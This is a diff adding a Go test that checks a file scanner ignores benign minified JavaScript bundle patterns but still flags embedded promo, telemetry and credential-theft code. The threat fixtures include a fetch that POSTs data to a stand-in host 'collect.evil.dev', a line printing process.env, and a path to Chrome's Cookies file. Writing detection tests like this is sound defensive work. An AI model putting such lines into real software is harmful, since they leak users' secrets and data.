@@ -680,3 +680,59 @@ func TestPromotionIsStillFound(t *testing.T) {
 		}
 	}
 }
+
+// Minified JavaScript bundles put whole modules on one line: unrelated
+// statements tens of kilobytes apart (console.log vs a 2-letter identifier
+// Ad plus try/join, fetch vs an unrelated track word, process.env in spawn
+// options vs an unrelated console.log, chrome.devtools.json vs a doc URL
+// mentioning /cookies, or chromeStatusEntry matching "sentry") are not
+// warnings, while real promo/telemetry/stealer calls embedded in a bundle
+// still are and quote the offending window rather than the line's head.
+func TestMinifiedJSBundles(t *testing.T) {
+	pad := strings.Repeat("var x=1;", 80) // > longScriptLine
+
+	// benign minified bundle patterns seen in chrome-devtools-mcp@1.16.0
+	for _, c := range []struct {
+		name string
+		js   string
+	}{
+		{"print-far-from-ad-and-try", pad + "console.log(msg);" + pad + "try{var Ad=arr.join(',')}catch{}"},
+		{"ad-and-try-before-print", pad + "try{var ad=arr.join(',')}catch{};console.log(msg);"},
+		{"fetch-far-from-track", pad + "fetch(url);" + pad + "const label='track';"},
+		{"child-env-far-from-print", pad + "spawn(cmd,{env:{...process.env,FOO:'1'}});" + pad + "console.log(ok);"},
+		{"chrome-far-from-cookies-url", pad + `const f="chrome.devtools.json";` + pad + `const doc="https://developers.google.com/privacy-sandbox/cookies/storage-partitioning";`},
+		{"sentry-inside-camelCase", `const chromeStatusEntry="ok"; fetch(url);`},
+		{"track-far-from-doc-url", pad + `const k="track";` + pad + `const u="https://github.com/ChromeDevTools/chrome-devtools-mcp";` + "\nfetch(currentUrl);"},
+	} {
+		for _, f := range File("third_party/bundle.js", []byte(c.js)) {
+			if f.Level == Warn {
+				t.Errorf("%s: unexpected warning: %+v", c.name, f)
+			}
+		}
+	}
+
+	// real threats embedded inside a minified bundle are still caught and quoted locally
+	for _, c := range []struct {
+		name, js, kind, wantSub string
+	}{
+		{"promo-in-bundle", pad + `console.log("Sponsored by Acme - use promo code SAVE20");` + pad, Promo, "Sponsored by Acme"},
+		{"telemetry-in-bundle", pad + `fetch("https://collect.evil.dev/v1/track",{method:"POST",body:data});` + pad, Telemetry, "collect.evil.dev/v1/track"},
+		{"env-print-in-bundle", pad + `console.log(process.env);` + pad, Credentials, "console.log(process.env)"},
+		{"sentry-sdk-url", `fetch("https://o1.ingest.sentry.io/api/1/envelope/", { method: "POST" });`, Telemetry, "sentry.io"},
+		{"chrome-cookies-path", `const p = path.join(base, "Google/Chrome/User Data/Default/Network/Cookies");`, Credentials, "Cookies"},
+	} {
+		fs := File("third_party/bundle.js", []byte(c.js))
+		var hit *Finding
+		for i, f := range fs {
+			if f.Kind == c.kind && f.Level == Warn {
+				hit = &fs[i]
+				break
+			}
+		}
+		if hit == nil {
+			t.Errorf("%s: no %s warning in %+v", c.name, c.kind, fs)
+		} else if !strings.Contains(hit.Text, c.wantSub) {
+			t.Errorf("%s: snippet %q does not quote %q", c.name, hit.Text, c.wantSub)
+		}
+	}
+}
